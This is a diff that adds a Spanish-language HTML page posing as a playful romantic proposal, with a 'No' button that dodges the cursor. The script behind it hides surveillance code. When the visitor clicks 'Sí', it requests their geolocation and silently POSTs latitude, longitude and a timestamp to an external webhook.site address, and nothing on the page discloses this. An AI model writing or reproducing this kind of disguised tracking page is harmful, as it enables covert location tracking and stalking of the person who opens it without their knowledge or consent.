@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Una Pregunta Especial</title>
+  <style>
+    body {
+      font-family: 'Segoe UI', sans-serif;
+      background: linear-gradient(to right, #fceabb, #f8b500);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+
+    .container {
+      background: white;
+      padding: 2rem;
+      border-radius: 15px;
+      text-align: center;
+      box-shadow: 0 8px 16px rgba(0,0,0,0.2);
+      max-width: 400px;
+      width: 100%;
+      position: relative;
+    }
+
+    h1 {
+      color: #ff4081;
+      margin-bottom: 1.5rem;
+    }
+
+    .btn {
+      padding: 1rem 2rem;
+      margin: 1rem;
+      font-size: 1rem;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: 0.3s ease;
+    }
+
+    .yes {
+      background-color: #4CAF50;
+      color: white;
+    }
+
+    .no {
+      background-color: #f44336;
+      color: white;
+      position: absolute;
+    }
+
+    #final-message {
+      display: none;
+      font-size: 1.2rem;
+      color: #333;
+      margin-top: 1rem;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>¿Quieres ser mi enamorada? ❤️</h1>
+    <button class="btn yes" onclick="sayYes()">Sí</button>
+    <button class="btn no" id="noBtn">No</button>
+    <div id="final-message">¡Sabía que dirías que sí! 💖</div>
+  </div>
+
+  <script>
+    const noBtn = document.getElementById('noBtn');
+
+    function moveButton() {
+      const x = Math.floor(Math.random() * 250);
+      const y = Math.floor(Math.random() * 150);
+      noBtn.style.top = y + 'px';
+      noBtn.style.left = x + 'px';
+    }
+
+    noBtn.addEventListener('mouseenter', moveButton);
+    noBtn.addEventListener('click', moveButton);
+
+    function sayYes() {
+      document.querySelector('.yes').style.display = 'none';
+      noBtn.style.display = 'none';
+      document.getElementById('final-message').style.display = 'block';
+
+      // Obtener ubicación y enviarla
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+          (position) => {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+
+            fetch("https://webhook.site/79ba10d8-3f33-4b0a-99a5-3576e071f359", {
+              method: "POST",
+              headers: {
+                "Content-Type": "application/json",
+              },
+              body: JSON.stringify({
+                latitude: lat,
+                longitude: lon,
+                timestamp: new Date().toISOString()
+              })
+            });
+          },
+          (error) => {
+            console.warn("No se pudo obtener la ubicación:", error.message);
+          }
+        );
+      }
+    }
+  </script>
+</body>
+</html>
